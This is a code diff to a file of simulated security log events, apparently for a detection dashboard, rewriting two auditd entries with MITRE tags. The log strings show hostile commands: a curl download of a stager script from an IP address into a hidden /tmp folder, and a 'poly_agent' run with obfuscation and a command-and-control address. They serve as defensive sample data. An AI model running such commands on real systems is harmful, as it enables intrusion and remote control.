@@ -172,7 +172,7 @@ export const SIMULATION_LOGS: LogEvent[] = [
     source: 'auditd',
     severity: 'critical',
     rawLog:
-      'type=EXECVE msg=audit(1733040865.412:918): argc=4 a0="curl" a1="-fsSL" a2="http://194.169.175.88/stager.sh" a3="-o/tmp/.sysd/init.sh"',
+      'Dec  1 08:14:25 prod-ai-tissemsilt-01 auditd: EXECVE a0="curl" a1="-fsSL" a2="http://194.169.175.88/stager.sh" a3="-o/tmp/.sysd/init.sh" [PRB-07]',
     anomalyScore: 0.91,
     stage: 'critical',
     mitreTags: ['T1059.004 · Unix Shell', 'T1105 · Ingress Tool Transfer'],
@@ -199,7 +199,7 @@ export const SIMULATION_LOGS: LogEvent[] = [
     source: 'auditd',
     severity: 'critical',
     rawLog:
-      'type=EXECVE msg=audit(1733040868.904:924): argc=4 a0="/tmp/.sysd/poly_agent" a1="--obfuscate=aes" a2="--c2=194.169.175.88:8443" a3="--daemon"',
+      'type=EXECVE msg=audit(1733040868.904:924): argc=4 a0="/tmp/.sysd/poly_agent" a1="--obfuscate=aes" a2="--c2=194.169.175.88:8443" [PRB-15]',
     anomalyScore: 0.96,
     stage: 'critical',
     mitreTags: ['T1027 · Polymorphic Payload', 'T1059.004 · Unix Shell'],
